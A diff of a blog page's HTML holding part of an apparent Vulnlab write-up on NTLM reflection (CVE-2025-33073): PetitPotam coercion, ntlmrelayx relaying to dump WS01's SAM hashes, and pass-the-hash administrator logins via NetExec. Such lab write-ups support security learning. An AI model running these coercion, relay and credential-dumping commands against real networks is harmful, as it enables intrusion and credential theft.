10.10.163.38    445    MS01             [+] MS01\administrator:&lt;REDACTED&gt; (Pwn3d!)</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc smb MS01.reflection.vl -u administrator -H &lt;REDACTED&gt; --local-auth</span>
+SMB         10.10.163.38    445    MS01             [*] Windows Server 2022 Build 20348 x64 (name:MS01) (domain:MS01) (signing:False) (SMBv1:False)
+SMB         10.10.163.38    445    MS01             [+] MS01\administrator:&lt;REDACTED&gt; (Pwn3d!)</pre></div></figure>
 <h4 id="WS01"><a href="#WS01" class="headerlink" title="WS01"></a>WS01</h4><p>The same steps for <code class="nb">WS01</code></p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>PetitPotam.py -d reflection.vl -u abbie.smith -p &#x27;&lt;REDACTED&gt;&#x27; localhost1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA WS01.reflection.vl</span><br><span class="line is-out"></span><br><span class="line is-out"></span><br><span class="line is-out">              ___            _        _      _        ___            _</span><br><span class="line is-out">             | _ \   ___    | |_     (_)    | |_     | _ \   ___    | |_    __ _    _ __</span><br><span class="line is-out">             |  _/  / -_)   |  _|    | |    |  _|    |  _/  / _ \   |  _|  / _` |  | &#x27;  \</span><br><span class="line is-out">            _|_|_   \___|   _\__|   _|_|_   _\__|   _|_|_   \___/   _\__|  \__,_|  |_|_|_|</span><br><span class="line is-out">          _| &quot;&quot;&quot; |_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_| &quot;&quot;&quot; |_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|</span><br><span class="line is-out">          &quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;</span><br><span class="line is-out"></span><br><span class="line is-out">              PoC to elicit machine account authentication via some MS-EFSRPC functions</span><br><span class="line is-out">                                      by topotam (@topotam77)</span><br><span class="line is-out"></span><br><span class="line is-out">                     Inspired by @tifkin_ &amp; @elad_shamir previous work on MS-RPRN</span><br><span class="line is-out"></span><br><span class="line is-out"></span><br><span class="line is-out"></span><br><span class="line is-out">Trying pipe lsarpc</span><br><span class="line is-out">[-] Connecting to ncacn_np:WS01.reflection.vl[\PIPE\lsarpc]</span><br><span class="line is-out">[+] Connected!</span><br><span class="line is-out">[+] Binding to c681d488-d850-11d0-8c52-00c04fd90f7e</span><br><span class="line is-out">[+] Successfully bound!</span><br><span class="line is-out">[-] Sending EfsRpcOpenFileRaw!</span><br><span class="line is-out">[-] Got RPC_ACCESS_DENIED!! EfsRpcOpenFileRaw is probably PATCHED!</span><br><span class="line is-out">[+] OK! Using unpatched function!</span><br><span class="line is-out">[-] Sending EfsRpcEncryptFileSrv!</span><br><span class="line is-out">[+] Got expected ERROR_BAD_NETPATH exception!!</span><br><span class="line is-out">[+] Attack worked!</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>PetitPotam.py -d reflection.vl -u abbie.smith -p &#x27;&lt;REDACTED&gt;&#x27; localhost1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA WS01.reflection.vl</span>
+
+
+              ___            _        _      _        ___            _
+             | _ \   ___    | |_     (_)    | |_     | _ \   ___    | |_    __ _    _ __
+             |  _/  / -_)   |  _|    | |    |  _|    |  _/  / _ \   |  _|  / _` |  | &#x27;  \
+            _|_|_   \___|   _\__|   _|_|_   _\__|   _|_|_   \___/   _\__|  \__,_|  |_|_|_|
+          _| &quot;&quot;&quot; |_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_| &quot;&quot;&quot; |_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|
+          &quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;
+
+              PoC to elicit machine account authentication via some MS-EFSRPC functions
+                                      by topotam (@topotam77)
+
+                     Inspired by @tifkin_ &amp; @elad_shamir previous work on MS-RPRN
+
+
+
+Trying pipe lsarpc
+[-] Connecting to ncacn_np:WS01.reflection.vl[\PIPE\lsarpc]
+[+] Connected!
+[+] Binding to c681d488-d850-11d0-8c52-00c04fd90f7e
+[+] Successfully bound!
+[-] Sending EfsRpcOpenFileRaw!
+[-] Got RPC_ACCESS_DENIED!! EfsRpcOpenFileRaw is probably PATCHED!
+[+] OK! Using unpatched function!
+[-] Sending EfsRpcEncryptFileSrv!
+[+] Got expected ERROR_BAD_NETPATH exception!!
+[+] Attack worked!</pre></div></figure>
 
 <p>ntlmrelayx dumps the SAM of <code class="nb">WS01</code></p>
-<figure class="highlight plaintext is-terminal is-folded" style="--fold-lines:30"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>ntlmrelayx.py -t &quot;smb://WS01.reflection.vl&quot; -smb2support</span><br><span class="line is-out">Impacket v0.13.0.dev0+20250415.195618.c384b5fb - Copyright Fortra, LLC and its affiliated companies</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Protocol Client IMAPS loaded..</span><br><span class="line is-out">[*] Protocol Client IMAP loaded..</span><br><span class="line is-out">[*] Protocol Client LDAPS loaded..</span><br><span class="line is-out">[*] Protocol Client LDAP loaded..</span><br><span class="line is-out">[*] Protocol Client SMTP loaded..</span><br><span class="line is-out">[*] Protocol Client RPC loaded..</span><br><span class="line is-out">[*] Protocol Client HTTPS loaded..</span><br><span class="line is-out">[*] Protocol Client HTTP loaded..</span><br><span class="line is-out">[*] Protocol Client DCSYNC loaded..</span><br><span class="line is-out">[*] Protocol Client SMB loaded..</span><br><span class="line is-out">[*] Protocol Client MSSQL loaded..</span><br><span class="line is-out">[*] Running in relay mode to single host</span><br><span class="line is-out">[*] Setting up SMB Server on port 445</span><br><span class="line is-out">[*] Setting up HTTP Server on port 80</span><br><span class="line is-out">[*] Setting up WCF Server on port 9389</span><br><span class="line is-out">[*] Setting up RAW Server on port 6666</span><br><span class="line is-out">[*] Multirelay disabled</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Servers started, waiting for connections</span><br><span class="line is-out">[*] SMBD-Thread-5 (process_request_thread): Received connection from 10.10.163.39, attacking target smb://WS01.reflection.vl</span><br><span class="line is-out">[*] Authenticating against smb://WS01.reflection.vl as / SUCCEED</span><br><span class="line is-out">[*] SMBD-Thread-7 (process_request_thread): Received connection from 10.10.163.39, attacking target smb://WS01.reflection.vl</span><br><span class="line is-out">[*] Service RemoteRegistry is in stopped state</span><br><span class="line is-out">[*] Authenticating against smb://WS01.reflection.vl as / SUCCEED</span><br><span class="line is-out">[*] Service RemoteRegistry is disabled, enabling it</span><br><span class="line is-out">[*] Starting service RemoteRegistry</span><br><span class="line is-out">[*] Target system bootKey: 0x7ed33ac4a19a5ea7635d402e58c0055f</span><br><span class="line is-out">[*] Target system bootKey: 0x7ed33ac4a19a5ea7635d402e58c0055f</span><br><span class="line is-out">[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)</span><br><span class="line is-out">[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)</span><br><span class="line is-out">Administrator:500:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::</span><br><span class="line is-out">Administrator:500:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::</span><br><span class="line is-out">Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::</span><br><span class="line is-out">Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::</span><br><span class="line is-out">DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::</span><br><span class="line is-out">DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::</span><br><span class="line is-out">WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:236728438532f0f1a57360173bda0575:::</span><br><span class="line is-out">WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:236728438532f0f1a57360173bda0575:::</span><br><span class="line is-out">labadm:1001:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::</span><br><span class="line is-out">[*] Done dumping SAM hashes for host: ws01.reflection.vl</span><br><span class="line is-out">labadm:1001:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::</span><br><span class="line is-out">[*] Done dumping SAM hashes for host: ws01.reflection.vl</span><br><span class="line is-out">[*] Stopping service RemoteRegistry</span><br><span class="line is-out">[*] Restoring the disabled state for service RemoteRegistry</span><br></pre></td></tr></table></div><div class="code-expand"><button type="button" aria-expanded="false" data-expand-code data-label="Show all 47 lines">Show all 47 lines</button></div></figure>
+<figure class="highlight plaintext is-terminal is-folded" style="--fold-lines:30"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>ntlmrelayx.py -t &quot;smb://WS01.reflection.vl&quot; -smb2support</span>
+Impacket v0.13.0.dev0+20250415.195618.c384b5fb - Copyright Fortra, LLC and its affiliated companies
+
+[*] Protocol Client IMAPS loaded..
+[*] Protocol Client IMAP loaded..
+[*] Protocol Client LDAPS loaded..
+[*] Protocol Client LDAP loaded..
+[*] Protocol Client SMTP loaded..
+[*] Protocol Client RPC loaded..
+[*] Protocol Client HTTPS loaded..
+[*] Protocol Client HTTP loaded..
+[*] Protocol Client DCSYNC loaded..
+[*] Protocol Client SMB loaded..
+[*] Protocol Client MSSQL loaded..
+[*] Running in relay mode to single host
+[*] Setting up SMB Server on port 445
+[*] Setting up HTTP Server on port 80
+[*] Setting up WCF Server on port 9389
+[*] Setting up RAW Server on port 6666
+[*] Multirelay disabled
+
+[*] Servers started, waiting for connections
+[*] SMBD-Thread-5 (process_request_thread): Received connection from 10.10.163.39, attacking target smb://WS01.reflection.vl
+[*] Authenticating against smb://WS01.reflection.vl as / SUCCEED
+[*] SMBD-Thread-7 (process_request_thread): Received connection from 10.10.163.39, attacking target smb://WS01.reflection.vl
+[*] Service RemoteRegistry is in stopped state
+[*] Authenticating against smb://WS01.reflection.vl as / SUCCEED
+[*] Service RemoteRegistry is disabled, enabling it
+[*] Starting service RemoteRegistry
+[*] Target system bootKey: 0x7ed33ac4a19a5ea7635d402e58c0055f
+[*] Target system bootKey: 0x7ed33ac4a19a5ea7635d402e58c0055f
+[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)
+[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:236728438532f0f1a57360173bda0575:::
+WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:236728438532f0f1a57360173bda0575:::
+labadm:1001:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::
+[*] Done dumping SAM hashes for host: ws01.reflection.vl
+labadm:1001:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::
+[*] Done dumping SAM hashes for host: ws01.reflection.vl
+[*] Stopping service RemoteRegistry
+[*] Restoring the disabled state for service RemoteRegistry</pre></div><div class="code-expand"><button type="button" aria-expanded="false" data-expand-code data-label="Show all 47 lines">Show all 47 lines</button></div></figure>
 
 <p>The local administrator hash works here too</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nxc smb WS01.reflection.vl -u administrator -H &lt;REDACTED&gt; --local-auth</span><br><span class="line is-out">SMB         10.10.163.39    445    WS01             [*] Windows 10 / Server 2019 Build 19041 x64 (name:WS01) (domain:WS01) (signing:False) (SMBv1:False)</span><br><span class="line is-out">SMB         10.10.163.39    445    WS01             [+] WS01\administrator:&lt;REDACTED&gt; (Pwn3d!)</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc smb WS01.reflection.vl -u administrator -H &lt;REDACTED&gt; --local-auth</span>
+SMB         10.10.163.39    445    WS01             [*] Windows 10 / Server 2019 Build 19041 x64 (name:WS01) (domain:WS01) (signing:False) (SMBv1:False)
+SMB         10.10.163.39    445    WS01             [+] WS01\administrator:&lt;REDACTED&gt; (Pwn3d!)</pre></div></figure>
 <h2 id="Resources"><a href="#Resources" class="headerlink" title="Resources"></a>Resources</h2><ul>
 <li><a target="_blank" rel="noopener" href="https://www.synacktiv.com/en/publications/ntlm-reflection-is-dead-long-live-ntlm-reflection-an-in-depth-analysis-of-cve-2025">https://www.synacktiv.com/en/publications/ntlm-reflection-is-dead-long-live-ntlm-reflection-an-in-depth-analysis-of-cve-2025</a></li>
 <li><a target="_blank" rel="noopener" href="https://blog.redteam-pentesting.de/2025/reflective-kerberos-relay-attack/">https://blog.redteam-pentesting.de/2025/reflective-kerberos-relay-attack/</a></li>
@@ -226,134 +466,58 @@
 <li><a target="_blank" rel="noopener" href="https://github.com/mverschu/CVE-2025-33073">https://github.com/mverschu/CVE-2025-33073</a></li>
 </ul>
 
-      </div>
-
-      <footer class="post-foot">
-        
-          <ul class="chips chips-lg"><li><a href="/tags/active-directory/">#active directory</a></li><li><a href="/tags/ntlm-relay/">#ntlm relay</a></li><li><a href="/tags/coercion/">#coercion</a></li><li><a href="/tags/vulnlab/">#vulnlab</a></li><li><a href="/tags/ntlm-reflection/">#ntlm reflection</a></li><li><a href="/tags/cve-2025-33073/">#cve-2025-33073</a></li></ul>
-        
-
-        
-
-        
-          <nav class="adjacent" aria-label="More posts">
-            
-            
-              <a class="adjacent-link" href="/Shibuya-Vulnlab/" rel="prev" style="--h: 194">
-                <span class="adjacent-dir"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m12 19-7-7 7-7" /><path d="M19 12H5" /></svg> Older</span>
-                <span class="adjacent-title">Shibuya - Vulnlab</span>
-              </a>
-            
-            
-              <a class="adjacent-link is-next" href="/AKTIVKATALOG-1-Hack-lu-CTF-2025/" rel="next" style="--h: 304">
-                <span class="adjacent-dir">Newer <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M5 12h14" /><path d="m12 5 7 7-7 7" /></svg></span>
-                <span class="adjacent-title">AKTIVKATALOG 1 - Hack.lu CTF 2025</span>
-              </a>
-            
-          </nav>
-        
-
-        
-          <section class="related">
-            <h2 class="section-label">Keep reading</h2>
-            <div class="related-grid">
-              
-                <a class="related-card" href="/AKTIVKATALOG-2-Hack-lu-CTF-2025/" style="--h: 295">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/aktivkatalog-2-hack-lu-ctf-2025-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">AKTIVKATALOG 2 - Hack.lu CTF 2025</span>
-                  <time datetime="2025-10-20T16:30:27.000Z">Oct 20, 2025</time>
-                </a>
-              
-                <a class="related-card" href="/Reflection-Vulnlab/" style="--h: 304">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/reflection-vulnlab-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">Reflection - Vulnlab</span>
-                  <time datetime="2024-08-18T22:34:29.000Z">Aug 18, 2024</time>
-                </a>
-              
-                <a class="related-card" href="/CrackMapExec-and-NetExec-Cheat-Sheet/" style="--h: 268">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/crackmapexec-and-netexec-cheat-sheet-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">NetExec Cheatsheet</span>
-                  <time datetime="2026-11-25T12:17:02.000Z">Nov 25, 2026</time>
-                </a>
-              
-            </div>
-          </section>
-        
-
-        
-
-      </footer>
     </div>
 
-    
+    <footer class="post-foot">
       
-      <button class="toc-btn" type="button" data-toc-open aria-expanded="false" aria-controls="toc" aria-label="On this page"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg></button>
-      <div class="toc-backdrop" data-toc-close></div>
-      <div class="post-side" id="toc" data-toc-panel>
-        <nav class="toc-box" data-toc aria-label="On this page">
-          <div class="toc-head">
-            <p class="section-label"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg> On this page</p>
-            <button class="icon-btn toc-x" type="button" data-toc-close aria-label="Close contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M18 6 6 18" /><path d="m6 6 12 12" /></svg></button>
-          </div>
-          <div class="toc-scroll" data-toc-scroll>
-            <div class="toc-inner" data-toc-inner>
-              <div class="toc-track" aria-hidden="true"><span data-toc-bar></span></div>
-              <ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#Conditions"><span class="toc-text">Conditions</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Attack"><span class="toc-text">Attack</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Registering-a-DNS-Record"><span class="toc-text">Registering a DNS Record</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Coercion"><span class="toc-text">Coercion</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Attack-Worked"><span class="toc-text">Attack Worked</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#MS01"><span class="toc-text">MS01</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#WS01"><span class="toc-text">WS01</span></a></li></ol></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Resources"><span class="toc-text">Resources</span></a></li></ol>
-            </div>
-          </div>
+        <ul class="post-tags" aria-label="Tags"><li><a href="/tags/active-directory/">#active directory</a></li><li><a href="/tags/ntlm-relay/">#ntlm relay</a></li><li><a href="/tags/coercion/">#coercion</a></li><li><a href="/tags/vulnlab/">#vulnlab</a></li><li><a href="/tags/ntlm-reflection/">#ntlm reflection</a></li><li><a href="/tags/cve-2025-33073/">#cve-2025-33073</a></li></ul>
+      
+
+      
+        <nav class="adjacent" aria-label="More posts">
+          
+          <a href="/Shibuya-Vulnlab/" rel="prev"><small>Older</small><span>Shibuya - Vulnlab</span></a>
+          <a class="is-next" href="/AKTIVKATALOG-1-Hack-lu-CTF-2025/" rel="next"><small>Newer</small><span>AKTIVKATALOG 1 - Hack.lu CTF 2025</span></a>
         </nav>
-      </div>
-    
+      
+
+      
+        <section class="related">
+          <h2>Keep reading</h2>
+          <ul><li><a href="/AKTIVKATALOG-2-Hack-lu-CTF-2025/">AKTIVKATALOG 2 - Hack.lu CTF 2025</a><time datetime="2025-10-20T16:30:27.000Z">Oct 2025</time></li><li><a href="/Reflection-Vulnlab/">Reflection - Vulnlab</a><time datetime="2024-08-18T22:34:29.000Z">Aug 2024</time></li><li><a href="/CrackMapExec-and-NetExec-Cheat-Sheet/">NetExec Cheatsheet</a><time datetime="2024-03-07T14:11:05.000Z">Mar 2024</time></li></ul>
+        </section>
+      
+
+      
+
+    </footer>
   </div>
+
+  
+    
+    <button class="toc-btn" type="button" data-toc-open aria-expanded="false" aria-controls="toc" aria-label="Contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg></button>
+    <div class="toc-backdrop" data-toc-close></div>
+    <div class="post-side" id="toc" data-toc-panel>
+      <nav class="toc-box" data-toc aria-label="Contents">
+        <div class="toc-head">
+          <p>Contents</p>
+          <button class="icon-btn toc-x" type="button" data-toc-close aria-label="Close contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M18 6 6 18" /><path d="m6 6 12 12" /></svg></button>
+        </div>
+        <div class="toc-scroll" data-toc-scroll><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#Conditions"><span class="toc-text">Conditions</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Attack"><span class="toc-text">Attack</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Registering-a-DNS-Record"><span class="toc-text">Registering a DNS Record</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Coercion"><span class="toc-text">Coercion</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Attack-Worked"><span class="toc-text">Attack Worked</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#MS01"><span class="toc-text">MS01</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#WS01"><span class="toc-text">WS01</span></a></li></ol></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Resources"><span class="toc-text">Resources</span></a></li></ol></div>
+      </nav>
+    </div>
+  
 </article>
 
   </main>
   
 <footer class="site-footer">
-  <div class="footer-inner">
-    <div class="footer-brand">
-      
-<svg class="wing-mark" viewBox="0 0 32 32" width="28" height="28" aria-hidden="true">
-  <defs>
-    <linearGradient id="wing-sheen-f" x1="0" y1="0" x2="1" y2="1">
-      <stop offset="0" stop-color="var(--sheen-a)"/>
-      <stop offset=".55" stop-color="var(--sheen-b)"/>
-      <stop offset="1" stop-color="var(--sheen-c)"/>
-    </linearGradient>
-  </defs>
-  <g fill="url(#wing-sheen-f)">
-    <path d="M15.2 14.6C12.4 6.8 6.4 2.9 3.4 4.6 0.6 6.2 2.2 12.6 8.6 14.9c2.1.8 4.3 1 6.6.9z"/>
-    <path d="M16.8 14.6c2.8-7.8 8.8-11.7 11.8-10 2.8 1.6 1.2 8-5.2 10.3-2.1.8-4.3 1-6.6.9z"/>
-    <path d="M15.2 17.2c-4.6-.4-8.6 1.2-9.6 4.4-.9 3 1.4 5.6 4.3 4.6 2.8-1 4.6-4.6 5.3-9z"/>
-    <path d="M16.8 17.2c4.6-.4 8.6 1.2 9.6 4.4.9 3-1.4 5.6-4.3 4.6-2.8-1-4.6-4.6-5.3-9z"/>
-  </g>
-  <rect x="15.35" y="10.5" width="1.3" height="15" rx=".65" fill="var(--ink)"/>
-</svg>
-
-      <p>&copy; 2023–2027 serioton</p>
-    </div>
-    <p class="footer-text">Posts are shared under <a target="_blank" href="https://creativecommons.org/licenses/by-nc-sa/4.0/" rel="license noopener noopener">CC BY-NC-SA 4.0</a></p>
+  <div class="wrap">
+    <p>&copy; 2023–2027 serioton</p>
+    
   </div>
 </footer>
-<button class="to-top" type="button" data-to-top aria-label="Back to top">
-  <svg class="to-top-ring" viewBox="0 0 40 40" aria-hidden="true"><circle cx="20" cy="20" r="18"/><circle class="to-top-fill" cx="20" cy="20" r="18" data-top-ring/></svg>
-  <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m5 12 7-7 7 7" /><path d="M12 19V5" /></svg>
-</button>
+<button class="to-top" type="button" data-to-top aria-label="Back to top"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m5 12 7-7 7 7" /><path d="M12 19V5" /></svg></button>
 
   <div class="search" data-search hidden
      data-index="/search.json"
@@ -379,7 +543,7 @@
 </div>
 
   
-<script src="/js/morpho.js" defer></script>
+<script src="/js/sumi.js" defer></script>
 
 
 
